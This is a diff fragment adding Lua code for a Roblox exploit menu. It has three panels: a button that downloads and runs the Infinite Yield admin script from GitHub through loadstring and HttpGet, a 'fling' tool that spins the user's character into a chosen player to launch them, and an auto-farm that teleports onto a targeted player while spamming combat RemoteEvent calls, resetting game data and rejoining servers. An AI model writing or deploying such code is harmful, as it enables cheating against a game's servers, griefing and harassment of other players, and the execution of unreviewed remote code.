+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "INFINITE YIELD"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 12
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local loadBtn = Instance.new("TextButton", content)
+    loadBtn.Size = UDim2.new(1, 0, 0, 32)
+    loadBtn.Position = UDim2.new(0, 0, 0, 8)
+    loadBtn.Text = "Load Infinite Yield"
+    loadBtn.Font = Enum.Font.GothamBold
+    loadBtn.TextSize = 13
+    loadBtn.BackgroundColor3 = Color3.fromRGB(124, 92, 255)
+    loadBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", loadBtn).CornerRadius = UDim.new(0, 6)
+
+    trackConnection(loadBtn.MouseButton1Click:Connect(function()
+        loadBtn.Text = "Loading..."
+        loadBtn.BackgroundColor3 = Color3.fromRGB(255, 150, 0)
+        loadBtn.AutoButtonColor = false
+        
+        task.spawn(function()
+            local success = pcall(function()
+                loadstring(game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"))()
+            end)
+            
+            if success then
+                loadBtn.Text = "✓ Loaded!"
+                loadBtn.BackgroundColor3 = Color3.fromRGB(0, 150, 60)
+            else
+                loadBtn.Text = "✗ Failed"
+                loadBtn.BackgroundColor3 = Color3.fromRGB(185, 28, 28)
+            end
+            
+            task.wait(2)
+            loadBtn.Text = "Load Infinite Yield"
+            loadBtn.BackgroundColor3 = Color3.fromRGB(124, 92, 255)
+            loadBtn.AutoButtonColor = true
+        end)
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            _G.karmazynInfiniteYield = nil
+        end)
+    end
+end
+
+do
+    local flingEnabled = false
+    local flingTarget = nil
+    local flingConn = nil
+    local selectedPlayer = nil
+    local spinAngle = 0
+    local spinSpeed = 180
+    local PREDICTION = 0.15
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 400, 0, 250)
+    win.Position = UDim2.new(0, 345, 0, 497)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "FLING"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 14
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local y = 0
+
+    local statusLabel = Instance.new("TextLabel", content)
+    statusLabel.Size = UDim2.new(1, 0, 0, 22)
+    statusLabel.Position = UDim2.new(0, 0, 0, y)
+    statusLabel.Text = "● OFF  |  Select a player"
+    statusLabel.Font = Enum.Font.GothamBold
+    statusLabel.TextSize = 12
+    statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Left
+    y += 26
+
+    local playerList = Instance.new("ScrollingFrame", content)
+    playerList.Size = UDim2.new(1, 0, 0, 100)
+    playerList.Position = UDim2.new(0, 0, 0, y)
+    playerList.BackgroundColor3 = Color3.fromRGB(35, 35, 40)
+    playerList.BorderSizePixel = 0
+    playerList.ScrollBarThickness = 3
+    playerList.ScrollBarImageColor3 = Color3.fromRGB(72, 74, 94)
+    playerList.CanvasSize = UDim2.new(0, 0, 0, 0)
+    playerList.AutomaticCanvasSize = Enum.AutomaticSize.Y
+    Instance.new("UICorner", playerList).CornerRadius = UDim.new(0, 5)
+
+    local listLayout = Instance.new("UIListLayout", playerList)
+    listLayout.Padding = UDim.new(0, 3)
+    listLayout.SortOrder = Enum.SortOrder.LayoutOrder
+    y += 112
+
+    local speedLabel = Instance.new("TextLabel", content)
+    speedLabel.Size = UDim2.new(0, 80, 0, 22)
+    speedLabel.Position = UDim2.new(0, 0, 0, y)
+    speedLabel.Text = "Spin Speed:"
+    speedLabel.Font = Enum.Font.Gotham
+    speedLabel.TextSize = 12
+    speedLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    speedLabel.BackgroundTransparency = 1
+    speedLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+    local speedBox = Instance.new("TextBox", content)
+    speedBox.Size = UDim2.new(0, 60, 0, 22)
+    speedBox.Position = UDim2.new(0, 85, 0, y)
+    speedBox.Text = tostring(spinSpeed)
+    speedBox.Font = Enum.Font.Code
+    speedBox.TextSize = 12
+    speedBox.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+    speedBox.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", speedBox).CornerRadius = UDim.new(0, 5)
+
+    trackConnection(speedBox.FocusLost:Connect(function()
+        local val = tonumber(speedBox.Text)
+        if val and val > 0 then
+            spinSpeed = val
+        else
+            speedBox.Text = tostring(spinSpeed)
+        end
+    end))
+
+    y += 30
+
+    local flingBtn = Instance.new("TextButton", content)
+    flingBtn.Size = UDim2.new(1, 0, 0, 32)
+    flingBtn.Position = UDim2.new(0, 0, 0, y)
+    flingBtn.Text = "START FLING"
+    flingBtn.Font = Enum.Font.GothamBold
+    flingBtn.TextSize = 13
+    flingBtn.BackgroundColor3 = Color3.fromRGB(180, 40, 40)
+    flingBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", flingBtn).CornerRadius = UDim.new(0, 6)
+
+    local function getRoot(char)
+        return char and (char:FindFirstChild("HumanoidRootPart") or char:FindFirstChild("UpperTorso") or char:FindFirstChild("Torso"))
+    end
+
+    local function stopFling()
+        flingEnabled = false
+        flingTarget = nil
+        spinAngle = 0
+        if flingConn then
+            flingConn:Disconnect()
+            flingConn = nil
+        end
+
+        local char = lp.Character
+        local hrp = char and getRoot(char)
+        local hum = char and char:FindFirstChildWhichIsA("Humanoid")
+        if hum then
+            hum.PlatformStand = false
+            hum.AutoRotate = true
+        end
+        if hrp then
+            hrp.AssemblyLinearVelocity = Vector3.zero
+            hrp.AssemblyAngularVelocity = Vector3.zero
+        end
+
+        statusLabel.Text = "● OFF  |  Select a player"
+        statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+        flingBtn.Text = "START FLING"
+        flingBtn.BackgroundColor3 = Color3.fromRGB(180, 40, 40)
+    end
+
+    local function startFling(targetPlayer)
+        if not targetPlayer or targetPlayer == lp then return end
+        local tChar = targetPlayer.Character
+        local tRoot = tChar and getRoot(tChar)
+        if not tRoot then return end
+
+        stopFling()
+
+        local char = lp.Character
+        local hrp = char and getRoot(char)
+        local hum = char and char:FindFirstChildWhichIsA("Humanoid")
+        if not hrp or not hum then return end
+
+        flingEnabled = true
+        flingTarget = targetPlayer
+        spinAngle = 0
+
+        hum.PlatformStand = true
+        hum.AutoRotate = false
+
+        statusLabel.Text = "● FLINGING  →  " .. targetPlayer.Name
+        statusLabel.TextColor3 = Color3.fromRGB(34, 197, 94)
+        flingBtn.Text = "STOP FLING"
+        flingBtn.BackgroundColor3 = Color3.fromRGB(0, 150, 60)
+
+        flingConn = trackConnection(RunService.Heartbeat:Connect(function(dt)
+            if not flingEnabled or not flingTarget or not flingTarget.Parent then
+                stopFling()
+                return
+            end
+
+            local tChar2 = flingTarget.Character
+            local tRoot2 = tChar2 and getRoot(tChar2)
+            local myHrp = lp.Character and getRoot(lp.Character)
+            local myHum = lp.Character and lp.Character:FindFirstChildWhichIsA("Humanoid")
+
+            if not tRoot2 or not myHrp or not myHum or myHum.Health <= 0 then
+                stopFling()
+                return
+            end
+
+            local targetVel = tRoot2.AssemblyLinearVelocity or Vector3.zero
+            local predictedPos = tRoot2.Position + (targetVel * PREDICTION)
+
+            spinAngle = spinAngle + (dt * spinSpeed)
+            if spinAngle > 360 then spinAngle = spinAngle - 360 end
+
+            myHrp.CFrame = CFrame.new(predictedPos) * CFrame.Angles(
+                math.rad(spinAngle * 3),
+                math.rad(spinAngle * 5),
+                math.rad(spinAngle * 2)
+            )
+
+            myHrp.AssemblyAngularVelocity = Vector3.new(0, 99999, 0)
+            myHrp.AssemblyLinearVelocity = Vector3.zero
+        end))
+    end
+
+    local function refreshFlingList()
+        for _, child in ipairs(playerList:GetChildren()) do
+            if child:IsA("TextButton") then child:Destroy() end
+        end
+
+        for _, p in ipairs(Players:GetPlayers()) do
+            if p ~= lp then
+                local btn = Instance.new("TextButton", playerList)
+                btn.Size = UDim2.new(1, -6, 0, 24)
+                btn.Text = p.Name
+                btn.Font = Enum.Font.Gotham
+                btn.TextSize = 12
+                btn.BackgroundColor3 = (selectedPlayer == p) and Color3.fromRGB(0, 140, 60) or Color3.fromRGB(25, 26, 36)
+                btn.TextColor3 = Color3.new(1,1,1)
+                btn.AutoButtonColor = false
+                Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 4)
+
+                trackConnection(btn.MouseButton1Click:Connect(function()
+                    selectedPlayer = p
+                    refreshFlingList()
+                    statusLabel.Text = "Selected: " .. p.Name
+                    statusLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+                end))
+            end
+        end
+    end
+
+    refreshFlingList()
+    trackConnection(Players.PlayerAdded:Connect(function() task.wait(0.3); refreshFlingList() end))
+    trackConnection(Players.PlayerRemoving:Connect(function(p)
+        if selectedPlayer == p then selectedPlayer = nil end
+        if flingTarget == p then stopFling() end
+        task.wait(0.3)
+        refreshFlingList()
+    end))
+
+    trackConnection(flingBtn.MouseButton1Click:Connect(function()
+        if flingEnabled then
+            stopFling()
+        else
+            if not selectedPlayer then
+                statusLabel.Text = "Select a player first!"
+                statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+                return
+            end
+            startFling(selectedPlayer)
+        end
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            stopFling()
+            _G.karmazynFling = nil
+        end)
+    end
+
+    _G.karmazynFling = {
+        Start = startFling,
+        Stop = stopFling,
+        IsActive = function() return flingEnabled end,
+        SetSpeed = function(speed) spinSpeed = speed end,
+    }
+end
+
+do
+    local userIdStr = tostring(lp.UserId)
+    local targetFileName = "ShindoInfRCTarget_" .. userIdStr .. ".txt"
+    local hitsFileName = "ShindoInfRCHits_" .. userIdStr .. ".txt"
+    local progressFileName = "ShindoInfRCProgress_" .. userIdStr .. ".txt"
+    local hasFileSystem = (writefile and readfile and isfile and delfile)
+
+    local isRunning = false
+    local selectedTarget = nil
+    local selectedKey = "v"
+    local savedHits = ""
+    local completedHits = 0
+
+    local function forgetTarget()
+        selectedTarget = nil
+        savedHits = ""
+        completedHits = 0
+        if hasFileSystem then
+            pcall(function()
+                if isfile(targetFileName) then delfile(targetFileName) end
+                if isfile(hitsFileName) then delfile(hitsFileName) end
+                if isfile(progressFileName) then delfile(progressFileName) end
+            end)
+        end
+    end
+
+    if hasFileSystem then
+        pcall(function()
+            if isfile(targetFileName) then
+                local t = readfile(targetFileName)
+                if t and t ~= "" then selectedTarget = t end
+            end
+            if isfile(hitsFileName) then
+                local h = readfile(hitsFileName)
+                if h and h ~= "" then savedHits = h end
+            end
+            if isfile(progressFileName) then
+                local p = tonumber(readfile(progressFileName))
+                if p then completedHits = p end
+            end
+        end)
+    end
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 320, 0, 420)
+    win.Position = UDim2.new(0, 15, 0, 710)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "INF RC"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 14
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local y = 0
+
+    local targetLabel = Instance.new("TextLabel", content)
+    targetLabel.Size = UDim2.new(1, 0, 0, 20)
+    targetLabel.Position = UDim2.new(0, 0, 0, y)
+    targetLabel.BackgroundTransparency = 1
+    targetLabel.Text = selectedTarget and ("TARGET: " .. selectedTarget) or "SELECT TARGET"
+    targetLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+    targetLabel.Font = Enum.Font.Gotham
+    targetLabel.TextSize = 11
+    targetLabel.TextXAlignment = Enum.TextXAlignment.Left
+    y += 22
+
+    local playerListFrame = Instance.new("ScrollingFrame", content)
+    playerListFrame.Size = UDim2.new(1, 0, 0, 100)
+    playerListFrame.Position = UDim2.new(0, 0, 0, y)
+    playerListFrame.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
+    playerListFrame.BorderSizePixel = 1
+    playerListFrame.BorderColor3 = Color3.fromRGB(35, 35, 35)
+    playerListFrame.CanvasSize = UDim2.new(0, 0, 0, 0)
+    playerListFrame.ScrollBarThickness = 2
+    Instance.new("UICorner", playerListFrame).CornerRadius = UDim.new(0, 4)
+    y += 108
+
+    local pListLayout = Instance.new("UIListLayout", playerListFrame)
+    pListLayout.SortOrder = Enum.SortOrder.LayoutOrder
+    pListLayout.Padding = UDim.new(0, 2)
+
+    local function refreshPlayerList()
+        for _, child in ipairs(playerListFrame:GetChildren()) do
+            if child:IsA("TextButton") then child:Destroy() end
+        end
+        for _, p in ipairs(Players:GetPlayers()) do
+            if p ~= lp then
+                local pBtn = Instance.new("TextButton", playerListFrame)
+                pBtn.Size = UDim2.new(1, 0, 0, 24)
+                pBtn.BackgroundColor3 = (selectedTarget == p.Name) and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(22, 22, 22)
+                pBtn.BorderSizePixel = 0
+                pBtn.Text = "  " .. p.Name
+                pBtn.TextColor3 = (selectedTarget == p.Name) and Color3.fromRGB(0, 0, 0) or Color3.fromRGB(200, 200, 200)
+                pBtn.Font = Enum.Font.Gotham
+                pBtn.TextSize = 12
+                pBtn.TextXAlignment = Enum.TextXAlignment.Left
+                Instance.new("UICorner", pBtn).CornerRadius = UDim.new(0, 4)
+
+                pBtn.MouseButton1Click:Connect(function()
+                    if isRunning then return end
+                    for _, btn in ipairs(playerListFrame:GetChildren()) do
+                        if btn:IsA("TextButton") then
+                            btn.BackgroundColor3 = Color3.fromRGB(22, 22, 22)
+                            btn.TextColor3 = Color3.fromRGB(200, 200, 200)
+                        end
+                    end
+                    pBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+                    pBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+                    selectedTarget = p.Name
+                    targetLabel.Text = "TARGET: " .. selectedTarget
+                    if hasFileSystem then writefile(targetFileName, selectedTarget) end
+                end)
+            end
+        end
+        playerListFrame.CanvasSize = UDim2.new(0, 0, 0, #game.Players:GetPlayers() * 26)
+    end
+    refreshPlayerList()
+    trackConnection(Players.PlayerAdded:Connect(refreshPlayerList))
+    trackConnection(Players.PlayerRemoving:Connect(refreshPlayerList))
+
+    local hitLabel = Instance.new("TextLabel", content)
+    hitLabel.Size = UDim2.new(1, 0, 0, 20)
+    hitLabel.Position = UDim2.new(0, 0, 0, y)
+    hitLabel.BackgroundTransparency = 1
+    hitLabel.Text = "TOTAL HITS AMOUNT"
+    hitLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+    hitLabel.Font = Enum.Font.Gotham
+    hitLabel.TextSize = 11
+    hitLabel.TextXAlignment = Enum.TextXAlignment.Left
+    y += 22
+
+    local hitBox = Instance.new("TextBox", content)
+    hitBox.Size = UDim2.new(1, 0, 0, 28)
+    hitBox.Position = UDim2.new(0, 0, 0, y)
+    hitBox.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
+    hitBox.BorderSizePixel = 1
+    hitBox.BorderColor3 = Color3.fromRGB(35, 35, 35)
+    hitBox.Text = savedHits
+    hitBox.PlaceholderText = "Ex: 15"
+    hitBox.PlaceholderColor3 = Color3.fromRGB(70, 70, 70)
+    hitBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+    hitBox.Font = Enum.Font.Gotham
+    hitBox.TextSize = 14
+    Instance.new("UICorner", hitBox).CornerRadius = UDim.new(0, 4)
+    y += 34
+
+    local keyLabel = Instance.new("TextLabel", content)
+    keyLabel.Size = UDim2.new(1, 0, 0, 20)
+    keyLabel.Position = UDim2.new(0, 0, 0, y)
+    keyLabel.BackgroundTransparency = 1
+    keyLabel.Text = "MOVEMENT / ATTACK KEY"
+    keyLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+    keyLabel.Font = Enum.Font.Gotham
+    keyLabel.TextSize = 11
+    keyLabel.TextXAlignment = Enum.TextXAlignment.Left
+    y += 22
+
+    local keyContainer = Instance.new("Frame", content)
+    keyContainer.Size = UDim2.new(1, 0, 0, 28)
+    keyContainer.Position = UDim2.new(0, 0, 0, y)
+    keyContainer.BackgroundTransparency = 1
+
+    local function createKeyBtn(key, xPos)
+        local kBtn = Instance.new("TextButton", keyContainer)
+        kBtn.Size = UDim2.new(0.31, 0, 1, 0)
+        kBtn.Position = UDim2.new(xPos, 0, 0, 0)
+        kBtn.BackgroundColor3 = key == selectedKey and Color3.fromRGB(255, 255, 255) or Color3.fromRGB(18, 18, 18)
+        kBtn.BorderSizePixel = 1
+        kBtn.BorderColor3 = Color3.fromRGB(35, 35, 35)
+        kBtn.Text = string.upper(key)
+        kBtn.TextColor3 = key == selectedKey and Color3.fromRGB(0, 0, 0) or Color3.fromRGB(200, 200, 200)
+        kBtn.Font = Enum.Font.GothamBold
+        kBtn.TextSize = 13
+        Instance.new("UICorner", kBtn).CornerRadius = UDim.new(0, 4)
+
+        kBtn.MouseButton1Click:Connect(function()
+            selectedKey = key
+            for _, child in ipairs(keyContainer:GetChildren()) do
+                if child:IsA("TextButton") then
+                    child.BackgroundColor3 = Color3.fromRGB(18, 18, 18)
+                    child.TextColor3 = Color3.fromRGB(200, 200, 200)
+                end
+            end
+            kBtn.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+            kBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+        end)
+    end
+    createKeyBtn("v", 0.0)
+    createKeyBtn("b", 0.35)
+    createKeyBtn("n", 0.70)
+    y += 34
+
+    local statusLabel = Instance.new("TextLabel", content)
+    statusLabel.Size = UDim2.new(1, 0, 0, 20)
+    statusLabel.Position = UDim2.new(0, 0, 0, y)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.Text = completedHits > 0 and ("[ Saved progress: " .. completedHits .. " done ]") or "[ Status: Ready ]"
+    statusLabel.TextColor3 = Color3.fromRGB(120, 120, 120)
+    statusLabel.Font = Enum.Font.Gotham
+    statusLabel.TextSize = 11
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Left
+    y += 24
+
+    local startBtn = Instance.new("TextButton", content)
+    startBtn.Size = UDim2.new(1, 0, 0, 32)
+    startBtn.Position = UDim2.new(0, 0, 0, y)
+    startBtn.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+    startBtn.BorderSizePixel = 0
+    startBtn.Text = "START PROCESS"
+    startBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+    startBtn.Font = Enum.Font.Gotham
+    startBtn.TextSize = 13
+    Instance.new("UICorner", startBtn).CornerRadius = UDim.new(0, 6)
+    y += 38
+
+    local resetBtn = Instance.new("TextButton", content)
+    resetBtn.Size = UDim2.new(1, 0, 0, 28)
+    resetBtn.Position = UDim2.new(0, 0, 0, y)
+    resetBtn.BackgroundColor3 = Color3.fromRGB(40, 20, 20)
+    resetBtn.BorderSizePixel = 1
+    resetBtn.BorderColor3 = Color3.fromRGB(80, 30, 30)
+    resetBtn.Text = "RESET / WIPE MEMORY"
+    resetBtn.TextColor3 = Color3.fromRGB(255, 100, 100)
+    resetBtn.Font = Enum.Font.Gotham
+    resetBtn.TextSize = 12
+    Instance.new("UICorner", resetBtn).CornerRadius = UDim.new(0, 6)
+    y += 34
+
+    local forceResetBtn = Instance.new("TextButton", content)
+    forceResetBtn.Size = UDim2.new(1, 0, 0, 28)
+    forceResetBtn.Position = UDim2.new(0, 0, 0, y)
+    forceResetBtn.BackgroundColor3 = Color3.fromRGB(20, 40, 40)
+    forceResetBtn.BorderSizePixel = 1
+    forceResetBtn.BorderColor3 = Color3.fromRGB(30, 80, 80)
+    forceResetBtn.Text = "FORCE IN-GAME RESET (DATA/SPIN)"
+    forceResetBtn.TextColor3 = Color3.fromRGB(100, 255, 255)
+    forceResetBtn.Font = Enum.Font.Gotham
+    forceResetBtn.TextSize = 11
+    Instance.new("UICorner", forceResetBtn).CornerRadius = UDim.new(0, 6)
+
+    local function findCombatUpdate()
+        local userFolder = workspace:FindFirstChild(lp.Name)
+        if userFolder then
+            local combat = userFolder:FindFirstChild("combat")
+            if combat then
+                local update = combat:FindFirstChild("update")
+                if update and update:IsA("RemoteEvent") then
+                    return update
+                end
+            end
+        end
+
+        for _, obj in ipairs(workspace:GetChildren()) do
+            if obj:IsA("Model") or obj:IsA("Folder") then
+                local combat = obj:FindFirstChild("combat")
+                if combat then
+                    local update = combat:FindFirstChild("update")
+                    if update and update:IsA("RemoteEvent") then
+                        return update
+                    end
+                end
+            end
+        end
+
+        for _, obj in ipairs(workspace:GetDescendants()) do
+            if obj:IsA("RemoteEvent") and string.lower(obj.Name) == "update" then
+                local parent = obj.Parent
+                if parent and string.lower(parent.Name) == "combat" then
+                    return obj
+                end
+            end
+        end
+        return nil
+    end
+
+    local function useRCMove(key)
+        pcall(function()
+            local combatUpdate = findCombatUpdate()
+            if combatUpdate then
+                combatUpdate:FireServer("key", string.lower(key))
+            end
+        end)
+    end
+
+    local function resetSpins()
+        pcall(function()
+            if event then
+                event:FireServer("band", "\128")
+            end
+        end)
+    end
+
+    local function waitForCharacter()
+        local char = lp.Character or lp.CharacterAdded:Wait()
+        char:WaitForChild("HumanoidRootPart", 20)
+        return char
+    end
+
+    local function rejoinServer()
+        statusLabel.Text = "[ Reconnecting... ]"
+        task.wait(1)
+        game:GetService("TeleportService"):Teleport(game.PlaceId, lp)
+    end
+
+    local function findTarget(name)
+        for _, p in ipairs(Players:GetPlayers()) do
+            if string.lower(p.Name) == string.lower(name) then
+                return p
+            end
+        end
+        return nil
+    end
+
+    local function teleportToTarget(target)
+        if not target or not target.Character then return false end
+        local hrp = target.Character:FindFirstChild("HumanoidRootPart")
+        local myHrp = lp.Character and lp.Character:FindFirstChild("HumanoidRootPart")
+        if not hrp or not myHrp then return false end
+        myHrp.CFrame = hrp.CFrame
+        return true
+    end
+
+    local function startFarm(targetName, maxHits, key)
+        if isRunning then return end
+        isRunning = true
+        startBtn.Text = "STOP"
+        startBtn.BackgroundColor3 = Color3.fromRGB(60, 60, 60)
+        startBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+
+        statusLabel.Text = "[ Waiting for character to load... ]"
+        waitForCharacter()
+        task.wait(2)
+
+        statusLabel.Text = "[ Searching for target player... ]"
+        local targetPlayer = findTarget(targetName)
+        local waitT = 0
+        while not targetPlayer and waitT < 25 and isRunning do
+            task.wait(1)
+            targetPlayer = findTarget(targetName)
+            waitT = waitT + 1
+        end
+
+        if not targetPlayer then
+            statusLabel.Text = "[ Error: Target not found ]"
+            isRunning = false
+            startBtn.Text = "START PROCESS"
+            startBtn.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+            startBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+            return
+        end
+
+        while isRunning and completedHits < maxHits do
+            local remaining = maxHits - completedHits
+            statusLabel.Text = "[ SPAMMING HIT: " .. (completedHits + 1) .. "/" .. maxHits .. " | Key: " .. string.upper(key) .. " ]"
+
+            local spamDuration = 1.5
+            local startTime = tick()
+            while (tick() - startTime) < spamDuration and isRunning do
+                teleportToTarget(targetPlayer)
+                useRCMove(key)
+                task.wait(0.05)
+            end
+
+            completedHits = completedHits + 1
+
+            if completedHits >= maxHits then
+                statusLabel.Text = "[ Last hit complete! Resetting data & rejoining... ]"
+                forgetTarget()
+                task.wait(0.5)
+                resetSpins()
+                task.wait(1)
+                rejoinServer()
+                return
+            end
+
+            if hasFileSystem then
+                pcall(function()
+                    writefile(progressFileName, tostring(completedHits))
+                end)
+            end
+
+            statusLabel.Text = "[ Waiting 4s... ]"
+            task.wait(4)
+
+            resetSpins()
+            task.wait(0.5)
+
+            rejoinServer()
+            return
+        end
+
+        forgetTarget()
+        targetLabel.Text = "SELECT TARGET"
+        hitBox.Text = ""
+        refreshPlayerList()
+        statusLabel.Text = "[ Completed & Memory Cleared! ]"
+        isRunning = false
+        startBtn.Text = "START PROCESS"
+        startBtn.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+        startBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+    end
+
+    resetBtn.MouseButton1Click:Connect(function()
+        isRunning = false
+        forgetTarget()
+        targetLabel.Text = "SELECT TARGET"
+        hitBox.Text = ""
+        statusLabel.Text = "[ Memory reset ]"
+        refreshPlayerList()
+    end)
+
+    forceResetBtn.MouseButton1Click:Connect(function()
+        statusLabel.Text = "[ Forcing Reset... ]"
+        pcall(function()
+            if event then
+                event:FireServer("band", "\128")
+                statusLabel.Text = "[ Reset Sent! Rejoining Server... ]"
+                task.wait(1)
+                game:GetService("TeleportService"):Teleport(game.PlaceId, lp)
+            else
+                statusLabel.Text = "[ Error: Cannot find reset event ]"
+            end
+        end)
+    end)
+
+    startBtn.MouseButton1Click:Connect(function()
+        local maxHits = tonumber(hitBox.Text)
+
+        if not selectedTarget then
+            statusLabel.Text = "[ Target not selected ]"
+            return
+        end
+
+        if not maxHits or maxHits <= 0 then
+            statusLabel.Text = "[ Enter hits amount ]"
+            return
+        end
+
+        savedHits = tostring(maxHits)
+        completedHits = 0
+        if hasFileSystem then
+            writefile(targetFileName, selectedTarget)
+            writefile(hitsFileName, savedHits)
+            writefile(progressFileName, "0")
+        end
+
+        if isRunning then
+            isRunning = false
+            statusLabel.Text = "[ Stopped by user ]"
+            startBtn.Text = "START PROCESS"
+            startBtn.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+            startBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+            return
+        end
+
+        coroutine.wrap(function()
+            startFarm(selectedTarget, maxHits, selectedKey)
+        end)()
+    end)
+
+    if selectedTarget and savedHits ~= "" then
+        task.spawn(function()
+            task.wait(4)
+            local maxHits = tonumber(savedHits)
+            if maxHits and completedHits < maxHits then
+                statusLabel.Text = "[ Auto-Resuming | Remaining " .. (maxHits - completedHits) .. " ]"
+                task.wait(1)
+                startFarm(selectedTarget, maxHits, selectedKey)
+            elseif maxHits and completedHits >= maxHits then
+                forgetTarget()
+                statusLabel.Text = "[ Memory cleared and ready ]"
+            end
+        end)
+    end
+
+    if registerCleanup then
+        registerCleanup(function()
+            isRunning = false
+            _G.karmazynInfRC = nil
+        end)
+    end
+
+    _G.karmazynInfRC = {
+        Start = startFarm,
+        Stop = function() isRunning = false end,
